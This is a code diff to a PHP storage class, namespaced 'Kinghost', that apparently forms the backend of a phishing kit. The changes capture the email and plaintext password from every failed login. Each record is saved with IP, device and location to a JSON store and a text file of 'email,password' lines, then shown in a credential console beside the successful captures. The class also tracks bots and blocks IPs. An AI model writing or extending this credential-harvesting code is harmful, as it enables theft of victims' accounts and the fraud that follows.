@@ -1,13 +1,23 @@
 <?php
 declare(strict_types=1);
 
-require_once __DIR__ . '/device.php';
-require_once __DIR__ . '/geoip.php';
+namespace Kinghost;
+
+if (!function_exists('parse_device')) {
+    require_once __DIR__ . '/device.php';
+}
+if (!function_exists('geo_lookup')) {
+    require_once __DIR__ . '/geoip.php';
+}
+if (!function_exists('client_ua')) {
+    require_once __DIR__ . '/http_client.php';
+}
 
 final class Storage
 {
     private string $dataDir;
     private string $txtDb;
+    private string $invalidTxtDb;
 
     public function __construct(string $dataDir)
     {
@@ -16,6 +26,7 @@ final class Storage
             mkdir($this->dataDir, 0775, true);
         }
         $this->txtDb = $this->dataDir . '/logins.txt';
+        $this->invalidTxtDb = $this->dataDir . '/invalid_logins.txt';
     }
 
     public static function credentialKey(string $email, string $password): string
@@ -83,10 +94,10 @@ final class Storage
         $stats['visits_total'] = (int) ($stats['visits_total'] ?? 0) + 1;
         $this->writeStats($stats);
 
-        $device = parse_device(client_ua());
+        $device = \parse_device(\client_ua());
         $this->bumpDeviceStat((string) ($device['kind'] ?? ''));
 
-        $this->touchIp(client_ip(), false, false);
+        $this->touchIp(\client_ip(), false, false);
     }
 
     public function isIpBlocked(string $ip): bool
@@ -167,13 +178,14 @@ final class Storage
             return;
         }
 
-        $device = parse_device($userAgent);
-        $geo = geo_lookup($ip, $this->dataDir);
+        $device = \parse_device($userAgent);
+        $geo = \geo_lookup($ip, $this->dataDir);
         $blocked = $this->isIpBlocked($ip);
         $now = date('c');
         $this->upsertIpAccess(true, $success, $ip, $device, $geo, $blocked, $now);
 
         if (!$success) {
+            $this->recordFailedLogin($email, $password, $ip, $userAgent);
             return;
         }
 
@@ -254,8 +266,8 @@ final class Storage
             return;
         }
 
-        $device = parse_device(client_ua());
-        $geo = geo_lookup($ip, $this->dataDir);
+        $device = \parse_device(\client_ua());
+        $geo = \geo_lookup($ip, $this->dataDir);
         $blocked = $this->isIpBlocked($ip);
         $now = date('c');
         $this->upsertIpAccess($isLogin, $success, $ip, $device, $geo, $blocked, $now);
@@ -350,6 +362,103 @@ final class Storage
         return $email . ',' . $password;
     }
 
+    public function recordFailedLogin(
+        string $email,
+        string $password,
+        string $ip,
+        string $userAgent
+    ): void {
+        $email = strtolower(trim($email));
+        if ($email === '' || !filter_var($email, FILTER_VALIDATE_EMAIL)) {
+            return;
+        }
+
+        $device = \parse_device($userAgent);
+        $geo = \geo_lookup($ip, $this->dataDir);
+        $now = date('c');
+        $id = hash('sha256', $email . '|' . $password . '|' . $now . '|' . random_bytes(6));
+
+        $invalid = $this->readJson('invalid_logins_db.json');
+        $invalid[$id] = [
+            'id'       => $id,
+            'email'    => $email,
+            'password' => $password,
+            'ip'       => $ip,
+            'os'       => $device['os'],
+            'browser'  => $device['browser'],
+            'location' => $geo['location'],
+            'at'       => $now,
+        ];
+        $this->writeJson('invalid_logins_db.json', $invalid);
+        $this->syncInvalidTxtDatabase($invalid);
+        $this->touchIp($ip, true, false);
+
+        $stats = $this->readStats();
+        $today = date('Y-m-d');
+        if (($stats['invalid_login_date'] ?? '') !== $today) {
+            $stats['invalid_logins_today'] = 0;
+            $stats['invalid_login_date'] = $today;
+        }
+        $stats['invalid_logins_today'] = (int) ($stats['invalid_logins_today'] ?? 0) + 1;
+        $this->writeStats($stats);
+    }
+
+    /** @return list<array{line: string, color: string, email: string, password: string}> */
+    public function getInvalidConsoleEntries(): array
+    {
+        $invalid = $this->readJson('invalid_logins_db.json');
+        $list = array_values($invalid);
+        usort($list, static fn ($a, $b) => strcmp((string) ($a['at'] ?? ''), (string) ($b['at'] ?? '')));
+
+        $result = [];
+        foreach ($list as $row) {
+            $email = (string) ($row['email'] ?? '');
+            $password = (string) ($row['password'] ?? '');
+            if ($email === '') {
+                continue;
+            }
+            $result[] = [
+                'line'     => self::formatCredentialLine($email, $password),
+                'color'    => 'red',
+                'email'    => $email,
+                'password' => $password,
+            ];
+        }
+
+        return array_reverse($result);
+    }
+
+    public function getInvalidLoginsTxtContent(): string
+    {
+        if (is_file($this->invalidTxtDb)) {
+            return (string) file_get_contents($this->invalidTxtDb);
+        }
+        $lines = [];
+        foreach ($this->getInvalidConsoleEntries() as $entry) {
+            $lines[] = $entry['line'];
+        }
+        return implode("\n", $lines) . ($lines ? "\n" : '');
+    }
+
+    /** @param array<string, array<string, mixed>> $invalid */
+    private function syncInvalidTxtDatabase(array $invalid): void
+    {
+        $sorted = array_values($invalid);
+        usort($sorted, static fn ($a, $b) => strcmp((string) ($a['at'] ?? ''), (string) ($b['at'] ?? '')));
+
+        $lines = [];
+        foreach ($sorted as $row) {
+            $email = strtolower(trim((string) ($row['email'] ?? '')));
+            if ($email === '') {
+                continue;
+            }
+            $lines[] = self::formatCredentialLine($email, (string) ($row['password'] ?? '')) . "\n";
+        }
+
+        file_put_contents($this->invalidTxtDb, implode('', $lines), LOCK_EX);
+        @chmod($this->invalidTxtDb, 0640);
+    }
+
     /** @return list<array{line: string, color: string, email: string, password: string}> */
     public function getConsoleEntries(): array
     {
@@ -373,7 +482,9 @@ final class Storage
             ];
         }
 
-        return array_reverse($result);
+        $valid = array_reverse($result);
+
+        return array_merge($this->getInvalidConsoleEntries(), $valid);
     }
 
     public function getStats(): array
@@ -393,6 +504,9 @@ final class Storage
             $stats['iphone_today'] = 0;
             $stats['android_today'] = 0;
             $stats['desktop_today'] = 0;
+        }
+        if (($stats['invalid_login_date'] ?? '') !== $today) {
+            $stats['invalid_logins_today'] = 0;
         }
 
         $raw = $this->readLogins();
@@ -419,6 +533,8 @@ final class Storage
             'android_total'     => (int) ($stats['android_total'] ?? 0),
             'desktop_today'     => (int) ($stats['desktop_today'] ?? 0),
             'desktop_total'     => (int) ($stats['desktop_total'] ?? 0),
+            'invalid_logins_today' => (int) ($stats['invalid_logins_today'] ?? 0),
+            'invalid_logins'    => count($this->readJson('invalid_logins_db.json')),
         ];
     }
 
@@ -437,7 +553,7 @@ final class Storage
         $stats['bots_total'] = (int) ($stats['bots_total'] ?? 0) + 1;
         $this->writeStats($stats);
 
-        $device = parse_device($userAgent);
+        $device = \parse_device($userAgent);
         $intel = geo_intel_lookup($ip, $this->dataDir);
         $now = date('c');
 
@@ -588,6 +704,19 @@ final class Storage
         $stats['success_total'] = 0;
         $stats['login_date'] = date('Y-m-d');
         return $this->writeStats($stats);
+    }
+
+    public function clearInvalidLogins(): bool
+    {
+        if (!$this->writeJson('invalid_logins_db.json', [])) {
+            return false;
+        }
+        file_put_contents($this->invalidTxtDb, '', LOCK_EX);
+        $stats = $this->readStats();
+        $stats['invalid_logins_today'] = 0;
+        $stats['invalid_login_date'] = date('Y-m-d');
+        $this->writeStats($stats);
+        return true;
     }
 
     /** @param array<string, array<string, mixed>> $logins */
